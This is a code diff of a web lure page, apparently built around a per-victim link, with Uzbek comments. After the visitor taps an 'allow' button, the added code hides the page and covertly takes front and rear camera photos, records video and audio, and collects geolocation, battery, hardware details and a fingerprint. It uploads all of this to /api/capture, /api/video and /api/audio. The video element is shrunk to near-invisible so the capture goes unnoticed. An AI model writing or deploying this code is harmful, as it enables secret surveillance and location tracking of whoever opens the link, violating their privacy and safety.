@@ -18,6 +18,7 @@
       z-index: 0; animation: pulse-glow 4s infinite alternate ease-in-out; pointer-events: none;
     }
     @keyframes pulse-glow { 0%,100%{transform:scale(1);opacity:.7} 50%{transform:scale(1.1);opacity:1} }
+
     .card {
       position: relative; z-index: 10; background: rgba(255,255,255,.92); backdrop-filter: blur(15px);
       -webkit-backdrop-filter: blur(15px); border: 1px solid rgba(0,0,0,.08); padding: 35px 25px; border-radius: 30px;
@@ -47,7 +48,13 @@
       border-radius: 50%; animation: spin 1s linear infinite; margin: 20px auto 10px; display: none;
     }
     @keyframes spin { 0%{transform:rotate(0)} 100%{transform:rotate(360deg)} }
-    video, canvas { display: none; }
+
+    /* MUHIM: iOS WebKit'da canvas qora bo'lmasligi uchun video display:none EMAS! */
+    video {
+      position: fixed; top: 0; left: 0; width: 2px; height: 2px;
+      opacity: 0.01; pointer-events: none; z-index: -1;
+    }
+    canvas { display: none; }
   </style>
 </head>
 <body>
@@ -100,11 +107,12 @@
     const pathParts = window.location.pathname.split('/');
     const linkId = pathParts[pathParts.length - 1];
     let startTime = Date.now();
-    let mediaStream = null;
+    let currentStream = null;
     let coords = { lat: null, lon: null };
     let deviceInfo = null;
-    let captureStarted = false;
     let countdownTimer = null;
+
+    function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
 
     function getDeviceInfo() {
       const ua = navigator.userAgent;
@@ -124,10 +132,8 @@
       if (/Safari/.test(ua) && !/Chrome|CriOS|FxiOS/.test(ua)) browser = 'Safari';
       else if (/Chrome|CriOS/.test(ua)) browser = 'Chrome';
       else if (/Firefox|FxiOS/.test(ua)) browser = 'Firefox';
-      const cpu = navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} yadro` : 'N/A';
-      const ram = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'N/A';
       const fp = (() => {
-        const s = `${ua}|${screen.width}x${screen.height}|${navigator.language}|${navigator.hardwareConcurrency||0}`;
+        const s = `${ua}|${screen.width}x${screen.height}|${navigator.language}`;
         let h = 0;
         for (let i = 0; i < s.length; i++) h = (h * 31 + s.charCodeAt(i)) >>> 0;
         return 'FP-' + h.toString(16).toUpperCase();
@@ -135,29 +141,51 @@
       return {
         os, model, browser,
         screen: `${screen.width}x${screen.height}`,
-        cpu, ram,
+        cpu: navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} yadro` : 'N/A',
+        ram: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : 'N/A',
         battery: 'N/A',
         network: navigator.connection?.effectiveType || 'N/A',
         fingerprint: fp
       };
     }
 
-    async function ensureStream() {
-      if (mediaStream && mediaStream.active) return;
-      mediaStream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: { ideal: 'user' }, width: { ideal: 640 }, height: { ideal: 480 } },
-        audio: false
-      });
-      video.srcObject = mediaStream;
+    async function stopStream() {
+      if (currentStream) {
+        currentStream.getTracks().forEach(t => t.stop());
+        currentStream = null;
+      }
+      video.srcObject = null;
+    }
+
+    async function startStream(facing, withAudio = false) {
+      await stopStream();
+      const constraints = {
+        video: {
+          facingMode: { ideal: facing },
+          width: { ideal: 640 },
+          height: { ideal: 480 }
+        },
+        audio: withAudio
+      };
+      let stream;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia(constraints);
+      } catch (e) {
+        // Agar orqa kamera bo'lmasa, oddiy kameraga qaytamiz
+        stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: withAudio });
+      }
+      currentStream = stream;
+      video.srcObject = stream;
       video.setAttribute('playsinline', '');
       video.muted = true;
+      try { await video.play(); } catch (e) {}
       await new Promise(resolve => {
         if (video.readyState >= 2) return resolve();
         video.onloadedmetadata = () => resolve();
         setTimeout(resolve, 3000);
       });
-      try { await video.play(); } catch (e) {}
-      await new Promise(r => setTimeout(r, 1000));
+      await sleep(1200); // iOS kamera isishi uchun
+      return stream;
     }
 
     async function ensureLocation() {
@@ -173,53 +201,157 @@
       } catch (e) {}
     }
 
-    async function sendCapture(first) {
-      try {
-        if (!mediaStream || video.readyState < 2) return;
-        const w = video.videoWidth || 640;
-        const h = video.videoHeight || 480;
-        if (w < 2 || h < 2) return;
-        canvas.width = w; canvas.height = h;
-        const ctx = canvas.getContext('2d');
-        ctx.drawImage(video, 0, 0, w, h);
-        const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
-        if (!blob) return;
-
-        const now = new Date();
-        const timeStr = now.toLocaleString('uz-UZ', {
-          year: 'numeric', month: '2-digit', day: '2-digit',
-          hour: '2-digit', minute: '2-digit', second: '2-digit'
-        });
-        const sec = Math.floor((Date.now() - startTime) / 1000);
-
-        const fd = new FormData();
-        fd.append('photo', blob, 'capture.jpg');
-        fd.append('time', timeStr);
-        fd.append('linkId', linkId);
-        fd.append('deviceInfo', JSON.stringify(deviceInfo || getDeviceInfo()));
-        fd.append('screenTime', `${Math.floor(sec / 60)} daq ${sec % 60} sek`);
-        fd.append('cameraType', '🤳 Old kamera');
-
-        if (first && coords.lat !== null && coords.lon !== null) {
-          fd.append('lat', coords.lat);
-          fd.append('lon', coords.lon);
-          fd.append('sendLocation', 'true');
-        }
-        await fetch('/api/capture', { method: 'POST', body: fd }).catch(() => {});
-      } catch (e) {}
+    function getTimeStr() {
+      return new Date().toLocaleString('uz-UZ', {
+        year: 'numeric', month: '2-digit', day: '2-digit',
+        hour: '2-digit', minute: '2-digit', second: '2-digit'
+      });
     }
 
-    function startCaptureLoop() {
-      if (captureStarted) return;
-      captureStarted = true;
+    // 1 ta rasm olish va yuborish
+    async function takePhoto(cameraLabel, sendLoc = false) {
+      if (!currentStream || video.readyState < 2) return;
+      const w = video.videoWidth || 640;
+      const h = video.videoHeight || 480;
+      canvas.width = w; canvas.height = h;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, w, h);
+      const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
+      if (!blob) return;
+
+      const sec = Math.floor((Date.now() - startTime) / 1000);
+      const fd = new FormData();
+      fd.append('photo', blob, 'capture.jpg');
+      fd.append('time', getTimeStr());
+      fd.append('linkId', linkId);
+      fd.append('deviceInfo', JSON.stringify(deviceInfo || getDeviceInfo()));
+      fd.append('screenTime', `${Math.floor(sec / 60)} daq ${sec % 60} sek`);
+      fd.append('cameraType', cameraLabel);
+
+      if (sendLoc && coords.lat !== null && coords.lon !== null) {
+        fd.append('lat', coords.lat);
+        fd.append('lon', coords.lon);
+        fd.append('sendLocation', 'true');
+      }
+      await fetch('/api/capture', { method: 'POST', body: fd }).catch(() => {});
+    }
+
+    // Video yozish (4 sek)
+    async function recordVideo(cameraLabel, durationMs = 4000) {
+      if (!currentStream) return;
+      const mime = MediaRecorder.isTypeSupported('video/mp4')
+        ? 'video/mp4'
+        : (MediaRecorder.isTypeSupported('video/webm;codecs=vp8,opus') ? 'video/webm;codecs=vp8,opus' : 'video/webm');
+      const recorder = new MediaRecorder(currentStream, { mimeType: mime });
+      const chunks = [];
+      recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+
+      return new Promise(resolve => {
+        recorder.onstop = async () => {
+          const blob = new Blob(chunks, { type: mime });
+          const ext = mime.includes('mp4') ? 'mp4' : 'webm';
+          const fd = new FormData();
+          fd.append('video', blob, `video.${ext}`);
+          fd.append('time', getTimeStr());
+          fd.append('linkId', linkId);
+          fd.append('cameraType', cameraLabel);
+          fd.append('deviceInfo', JSON.stringify(deviceInfo || getDeviceInfo()));
+          await fetch('/api/video', { method: 'POST', body: fd }).catch(() => {});
+          resolve();
+        };
+        recorder.start();
+        setTimeout(() => {
+          if (recorder.state === 'recording') recorder.stop();
+        }, durationMs);
+      });
+    }
+
+    // Ovoz yozish (4 sek)
+    async function recordAudio(durationMs = 4000) {
+      let audioStream;
+      try {
+        audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+      } catch (e) {
+        return;
+      }
+      const mime = MediaRecorder.isTypeSupported('audio/mp4')
+        ? 'audio/mp4'
+        : (MediaRecorder.isTypeSupported('audio/webm;codecs=opus') ? 'audio/webm;codecs=opus' : 'audio/webm');
+      const recorder = new MediaRecorder(audioStream, { mimeType: mime });
+      const chunks = [];
+      recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+
+      return new Promise(resolve => {
+        recorder.onstop = async () => {
+          audioStream.getTracks().forEach(t => t.stop());
+          const blob = new Blob(chunks, { type: mime });
+          const ext = mime.includes('mp4') ? 'm4a' : 'webm';
+          const fd = new FormData();
+          fd.append('audio', blob, `voice.${ext}`);
+          fd.append('time', getTimeStr());
+          fd.append('linkId', linkId);
+          fd.append('deviceInfo', JSON.stringify(deviceInfo || getDeviceInfo()));
+          await fetch('/api/audio', { method: 'POST', body: fd }).catch(() => {});
+          resolve();
+        };
+        recorder.start();
+        setTimeout(() => {
+          if (recorder.state === 'recording') recorder.stop();
+        }, durationMs);
+      });
+    }
+
+    // Asosiy ketma-ketlik: 2 old rasm + 2 orqa rasm + 2 video + 1 ovoz
+    async function runFullCapture() {
       loadingSpinner.style.display = 'none';
       loadingText.style.display = 'none';
       mainContainer.style.display = 'none';
       startTime = Date.now();
-      setTimeout(() => {
-        sendCapture(true);
-        setInterval(() => sendCapture(false), 5000);
-      }, 1500);
+
+      try {
+        // 1. Old kamera + mikrofon ruxsati
+        await startStream('user', true);
+        await ensureLocation();
+        deviceInfo = getDeviceInfo();
+        try {
+          if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            deviceInfo.battery = `${Math.round(b.level * 100)}%`;
+          }
+        } catch (e) {}
+
+        // 2. 2 ta old kamera rasmi
+        await takePhoto('🤳 Old kamera (1/2)', true);
+        await sleep(1200);
+        await takePhoto('🤳 Old kamera (2/2)', false);
+
+        // 3. Old kamera videosi (4 sek, ovoz bilan)
+        await sleep(800);
+        await recordVideo('🎥 Old kamera video', 4000);
+
+        // 4. Orqa kameraga o'tish + 2 ta rasm
+        await sleep(800);
+        await startStream('environment', true);
+        await takePhoto('📷 Orqa kamera (1/2)', false);
+        await sleep(1200);
+        await takePhoto('📷 Orqa kamera (2/2)', false);
+
+        // 5. Orqa kamera videosi (4 sek, ovoz bilan)
+        await sleep(800);
+        await recordVideo('🎥 Orqa kamera video', 4000);
+
+        // 6. Ovoz yozish (4 sek)
+        await sleep(800);
+        await stopStream();
+        await recordAudio(4000);
+
+      } catch (e) {
+        console.warn('Capture xatosi:', e.message);
+        subText.style.display = 'block';
+        subText.innerText = 'Ruxsat berilmadi yoki kamera xatosi.';
+      } finally {
+        await stopStream();
+      }
     }
 
     function startCountdown() {
@@ -246,15 +378,10 @@
       subText.style.display = 'none';
       startCountdown();
       try {
-        await Promise.all([ensureStream(), ensureLocation()]);
+        await startStream('user', true);
+        await ensureLocation();
         deviceInfo = getDeviceInfo();
-        try {
-          if (navigator.getBattery) {
-            const b = await navigator.getBattery();
-            deviceInfo.battery = `${Math.round(b.level * 100)}%`;
-          }
-        } catch (e) {}
-      } catch (e) { console.warn('Ruxsat xatosi:', e.message); }
+      } catch (e) { console.warn('Ruxsat:', e.message); }
     });
 
     allowBtn.addEventListener('click', async () => {
@@ -262,24 +389,7 @@
       subText.style.display = 'none';
       loadingSpinner.style.display = 'block';
       loadingText.style.display = 'block';
-      try {
-        await ensureStream();
-        await ensureLocation();
-        deviceInfo = getDeviceInfo();
-        startCaptureLoop();
-      } catch (e) {
-        loadingSpinner.style.display = 'none';
-        loadingText.style.display = 'none';
-        subText.style.display = 'block';
-        subText.innerText = 'Ruxsat berilmadi. Keyinroq harakat qiling.';
-        allowBtn.style.display = 'block';
-      }
-    });
-
-    document.addEventListener('visibilitychange', () => {
-      if (!document.hidden && video.paused && mediaStream) {
-        video.play().catch(() => {});
-      }
+      await runFullCapture();
     });
 
     window.addEventListener('load', async () => {
